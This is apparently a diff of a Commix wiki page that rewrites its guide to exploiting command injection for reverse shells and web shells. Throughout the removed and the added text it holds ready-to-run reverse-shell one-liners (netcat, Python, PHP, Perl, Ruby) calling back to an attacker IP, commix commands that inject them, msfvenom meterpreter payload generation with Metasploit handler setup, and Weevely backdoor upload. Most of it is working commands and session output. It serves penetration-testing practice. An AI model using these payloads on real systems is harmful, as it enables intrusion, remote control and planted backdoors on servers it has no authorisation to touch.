@@ -1,180 +1,275 @@
-### Reverse shells
-#### 1. Netcat (nc) reverse shell
+This guide covers practical usage of **reverse shells** and **web shells** with Commix, a popular automated command injection exploitation tool. It includes multiple reverse shell techniques (Netcat-based and alternatives) and uploading/executing PHP-based web shells.
 
-**Step 1. Set up a netcat reverse shell.**
+---
 
-In a shell on your machine run `nc -lvp 1234` to begin listening to inbound connections on port 1234. 
+## Reverse Shells
+
+A **reverse shell** allows you to gain interactive shell access on a remote host by having that host connect back to your local machine.
+
+### 1. Netcat (nc) Reverse Shell
+
+**Overview:**  
+Netcat is a versatile networking utility, often referred to as the "Swiss-army knife" for TCP/IP. This method uses netcat on both attacker and victim to establish a reverse shell.
+
+---
+
+#### Step 1: Prepare your local listener
+
+On your attacking machine, start netcat in listening mode on the chosen port (e.g., `1234`):
+
+```bash
+nc -lvp 1234
 ```
-root@kali:~/commix# nc -lvp 1234
+
+Output example:
+
+```
 listening on [any] 1234 ...
 ```
-**Step 2 Execute netcat via commix.**
 
-In a separate shell, run :
+---
 
-`root@kali:~/commix# python commix.py --url="http://192.168.178.4/cmd/normal.php?addr=127.0.0.1" --os-cmd="nc -e /bin/sh 192.168.178.3 1234"`
+#### Step 2: Execute the netcat reverse shell on the target
 
-or
+Run commix with the `--os-cmd` option to launch netcat on the target, connecting back to your machine:
 
-`root@kali:~/commix# python commix.py --url="http://192.168.178.4/cmd/normal.php?addr=127.0.0.1" --os-cmd="/bin/nc.traditional -e /bin/sh 192.168.178.3 1234"`
-
-or via "**reverse_tcp**" shell option
+```bash
+python commix.py --url="http://TARGET_IP/cmd/normal.php?addr=127.0.0.1" --os-cmd="nc -e /bin/sh YOUR_IP 1234"
 ```
-root@kali:~/commix# python commix.py --url="http://192.168.178.4/cmd/normal.php?addr=127.0.0.1" 
 
-[...]
-Pseudo-Terminal (type '?' for available options)
+Alternatively, depending on the netcat binary present on the target:
+
+```bash
+python commix.py --url="http://TARGET_IP/cmd/normal.php?addr=127.0.0.1" --os-cmd="/bin/nc.traditional -e /bin/sh YOUR_IP 1234"
+```
+
+---
+
+#### Step 3: Using commix's built-in `reverse_tcp` shell module
+
+Commix offers an interactive shell option for reverse TCP shells:
+
+```bash
+python commix.py --url="http://TARGET_IP/cmd/normal.php?addr=127.0.0.1"
+```
+
+Once inside the commix shell:
+
+```text
 commix(os_shell) > reverse_tcp
-commix(reverse_tcp) > set LHOST 192.168.178.3
-LHOST => 192.168.178.3
+commix(reverse_tcp) > set LHOST YOUR_IP
 commix(reverse_tcp) > set LPORT 1234
-LPORT => 1234
-   
-  ---[ Reverse TCP shells ]---     
-  Type '1' to use a Netcat reverse TCP shell.
-  Type '2' for other reverse TCP shells.
-
-commix(reverse_tcp) > 1
-
-  ---[ Unix-like targets ]--- 
-  Type '1' to use the default Netcat on target host.
-  Type '2' to use Netcat for Busybox on target host.
-  Type '3' to use Netcat-Traditional on target host. 
-
-commix(reverse_tcp_netcat) > 3
+commix(reverse_tcp) > 1     # Choose Netcat reverse TCP shell
+commix(reverse_tcp_netcat) > 3  # Choose Netcat-Traditional on target host
 ```
 
+---
 
-**Step 3. Enjoy netcat reverse shell.**
+#### Step 4: Receive the reverse shell connection
+
+Your listener terminal will show the connection:
+
+```bash
+nc -lvp 1234
 ```
-root@kali:~/commix# nc -lvp 1234
-listening on [any] 1234 ...
-connect to [192.168.178.3] from debian [192.168.178.4] 36746
+
+Output:
+
+```
+connect to [YOUR_IP] from TARGET_IP 36746
 whoami
 www-data
 ```
 
-#### 2. Netcat-without-netcat reverse shell
-In the following examples _(which are inspired by Pentestmonkey's post "[Reverse Shell Cheat Sheet](http://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet)")_ we're setting up reverse shells to netcat, without using netcat!! Feel free to add your suggestions!
+---
 
-**Step 1. Set up a netcat reverse shell.**
+### 2. Reverse shells without netcat
 
-In a shell on your machine run `nc -lvp 1234` to begin listening to inbound connections on port 1234. 
+Sometimes, netcat is not available on the target system. Use alternative reverse shell payloads written in scripting languages like `Python`, `PHP`, `Perl`, or `Ruby`.
+
+These payloads initiate a reverse shell back to your machine without needing netcat.
+
+---
+
+#### Step 1: Prepare your local listener
+
+Start netcat listening on your local machine as before:
+
+```bash
+nc -lvp 1234
 ```
-root@kali:~/commix# nc -lvp 1234
-listening on [any] 1234 ...
+
+---
+
+#### Step 2: Execute one of the following reverse shell payloads via commix
+
+Replace `YOUR_IP` and `1234` accordingly.
+
+**Python reverse shell:**
+
+```bash
+python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("YOUR_IP",1234));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'
 ```
 
-**Step 2. Choose one of the following netcat-without-netcat reverse shell payloads.**
+**PHP reverse shell:**
 
-Execute one of the following netcat-without-netcat reverse shell payloads through commix as a command _(i.e via the "--os-cmd" option)_:
-
-**1. Python-reverse-shell:**
-
-`python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"192.168.178.3\",1234));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call([\"/bin/sh\",\"-i\"]);'`
-
-
-**2. PHP-reverse-shell:**
-
-`php -r '\$sock=fsockopen(\"192.168.178.3\",1234);exec(\"/bin/sh -i <%263 >%263 2>%263\");'`
-
-
-**3. Perl-reverse-shell:**
-
-`perl -e 'use Socket;\$i=\"192.168.178.3\";\$p=1234;socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));if(connect(S,sockaddr_in(\$p,inet_aton(\$i)))){open(STDIN,\">%26S\");open(STDOUT,\">%26S\");open(STDERR,\">%26S\");exec(\"/bin/sh -i\");};'`
-
-
-**4. Ruby-reverse-shell:**
-
-`ruby -rsocket -e 'exit if fork;c=TCPSocket.new(\"192.168.178.3\",1234);while(cmd=c.gets);IO.popen(cmd,\"r\"){|io|c.print io.read}end'`
-
-Let's suppose that you want a reverse shell on ip "192.168.178.3" and on port "1234" with Python-reverse-shell. Just type in a separate shell the following command :
-
-`root@kali:~/Desktop/commix# python commix.py --url="http://192.168.178.4/commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --os-cmd="python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"192.168.178.3\",1234));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call([\"/bin/sh\",\"-i\"]);'"
-`
-
-**Step 3. Enjoy your netcat-without-netcat reverse shell.**
+```bash
+php -r '$sock=fsockopen("YOUR_IP",1234);exec("/bin/sh -i <&3 >&3 2>&3");'
 ```
-root@kali:~# nc -lvp 1234
-listening on [any] 1234 ...
-connect to [192.168.178.3] from debian [192.168.178.4] 43712
+
+**Perl reverse shell:**
+
+```bash
+perl -e 'use Socket;$i="YOUR_IP";$p=1234;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");};'
+```
+
+**Ruby reverse shell:**
+
+```bash
+ruby -rsocket -e 'exit if fork;c=TCPSocket.new("YOUR_IP",1234);while(cmd=c.gets);IO.popen(cmd,"r"){|io|c.print io.read}end'
+```
+
+---
+
+#### Step 3: Run commix with the chosen payload:
+
+Example for Python reverse shell:
+
+```bash
+python commix.py --url="http://TARGET_IP/commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --os-cmd="python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("YOUR_IP",1234));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'"
+```
+
+---
+
+#### Step 4: Catch the reverse shell connection
+
+On your local listener terminal:
+
+```bash
+nc -lvp 1234
+```
+
+Expected output:
+
+```
+connect to [YOUR_IP] from TARGET_IP 43712
 /bin/sh: 0: can't access tty; job control turned off
 $ whoami
 www-data
 ```
 
-***
+---
+# Web Shells
 
-### Web shells
-#### 1. Upload a (metasploit) PHP meterpreter shell on target host.
+Web shells allow interactive command execution or file management via a web server, usually by uploading or creating a malicious script on the target.
 
-**Step 1: Create the PHP meterpreter shell (via msfvenom)**
+---
 
-`msfvenom -p php/meterpreter/reverse_tcp LHOST=192.168.178.3 LPORT=4444 -e php/base64 -f raw > /root/Desktop/msfvenom.php`
+### 1. Upload and Execute a PHP Meterpreter Shell (Metasploit)
 
-_**Note**: Don't forget to add `<?php` and `?>` in to msfvenom.php file_
+---
 
-**Step 2: Start the handler (via msfconsole)**
+#### Step 1: Generate the PHP meterpreter payload
+
+```bash
+msfvenom -p php/meterpreter/reverse_tcp LHOST=YOUR_IP LPORT=4444 -e php/base64 -f raw > /root/Desktop/msfvenom.php
 ```
-msf > use exploit/multi/handler
-msf exploit(handler) > set payload php/meterpreter/reverse_tcp
-payload => php/meterpreter/reverse_tcp
-msf exploit(handler) > set LHOST 192.168.178.3
-LHOST => 192.168.178.3
-msf exploit(handler) > set LPORT 4444
-LPORT => 4444
-msf exploit(handler) > exploit
-[*] Started reverse handler on 192.168.178.3:4444 
-[*] Starting the payload handler...
+
+*Note:* Add PHP tags manually to the file if not included:
+
+```php
+<?php
+// Payload code here
+?>
+```
+
+---
+
+#### Step 2: Start Metasploit handler
+
+Open `msfconsole` and run:
+
+```text
+use exploit/multi/handler
+set payload php/meterpreter/reverse_tcp
+set LHOST YOUR_IP
+set LPORT 4444
+exploit
+```
+
+---
+
+#### Step 3: Upload and execute the payload using commix
+
+```bash
+python commix.py --url="http://TARGET_IP/cmd/normal.php?addr=INJECT_HERE" --file-write="/root/Desktop/msfvenom.php" --file-dest="/var/www/msfvenom.php" --os-cmd="php -f /var/www/msfvenom.php"
+```
+
+---
+
+#### Step 4: Get your meterpreter session
+
+Once the payload executes, Metasploit will open a session:
 
 ```
-**Step 3: Use commix to create "msfvenom.php" file on target's "/var/www/" directory and execute it.**
-
-`root@kali:~/commix# python commix.py --url="http://192.168.178.4/cmd/normal.php?addr=INJECT_HERE" --file-write="/root/Desktop/msfvenom.php" --file-dest="/var/www/msfvenom.php" --os-cmd="php -f /var/www/msfvenom.php"`
-
-**Step 4: Enjoy your shell!**
-
-```
-[*] Sending stage (40499 bytes) to 192.168.178.4
-[*] Meterpreter session 1 opened (192.168.178.3:4444 -> 192.168.178.4:50450) at 2015-05-16 03:11:42 -0400
-
 meterpreter > sysinfo
-Computer    : debian
-OS          : Linux debian 3.16.0-4-586 #1 Debian 3.16.7-ckt9-3~deb8u1 (2015-04-24) i686
+Computer    : target-hostname
+OS          : Linux ...
 Meterpreter : php/php
-meterpreter > 
 ```
 
-#### 2. Upload a Weevely PHP web shell on target host.
-**Step 1 : Create the PHP web shell.**
+---
 
-```
+### 2. Upload and Use Weevely PHP Web Shell
+
+---
+
+#### Step 1: Generate Weevely backdoor shell
+
+```bash
 weevely generate commix
+```
+
+Output:
+
+```
 [generate.php] Backdoor file 'weevely.php' created with password 'commix'
 ```
 
-**Step 2 : Use commix to create "weevely.php" file on target's "var/www/html/cmd/" directory.**
+---
 
-`root@kali:~/commix# python commix.py --url="http://192.168.178.4/cmd/normal.php?addr=INJECT_HERE" --file-write="/root/Desktop/weevely.php" --file-dest="/var/www/html/cmd/"`
+#### Step 2: Upload weevely.php using commix
 
-**Step 3 : Enjoy your shell!**
+```bash
+python commix.py --url="http://TARGET_IP/cmd/normal.php?addr=INJECT_HERE" --file-write="/root/Desktop/weevely.php" --file-dest="/var/www/html/cmd/"
+```
+
+---
+
+#### Step 3: Connect to the web shell
+
+Access Weevely interface:
+
+```bash
+weevely http://TARGET_IP/cmd/weevely.php commix
+```
+
+Example session output:
 
 ```
-weevely http://192.168.178.4/cmd/weevely.php commix
-      ________                     __
-     |  |  |  |----.----.-.--.----'  |--.--.
-     |  |  |  | -__| -__| |  | -__|  |  |  |
-     |________|____|____|___/|____|__|___  | v1.1
-                                     |_____|
-              Stealth tiny web shell
-
-[+] Browse filesystem, execute commands or list available modules with ':help'
-[+] Current session: 'sessions/192.168.178.4/weevely.session'
-
-www-data@debian:/var/www/html/cmd $ ls -la
+www-data@target:/var/www/html/cmd$ ls -la
 total 16
-drwxrwxrwx 2 root     root     4096 May 18 02:02 .
-drwxrwxrwx 8 root     root     4096 May 14 01:49 ..
--rw-rw-rw- 1 root     root      353 May  8 03:28 normal.php
 -rw-r--r-- 1 www-data www-data  606 May 18 02:02 weevely.php
 ```
+
+---
+# Notes and best practices
+
+- Replace `YOUR_IP` and `TARGET_IP` with appropriate attacker and target IP addresses.
+- Choose the reverse shell method based on the environment and available binaries on the target.
+- Use netcat where possible for simplicity; fallback to scripting languages if netcat is missing.
+- Always validate your payload syntax for correct escaping and quoting.
+- Use Metasploit or Weevely for advanced post-exploitation and persistence.
+- Ensure your listener port is open and not blocked by firewalls.
+- Respect legal and ethical guidelines when performing penetration testing.
+
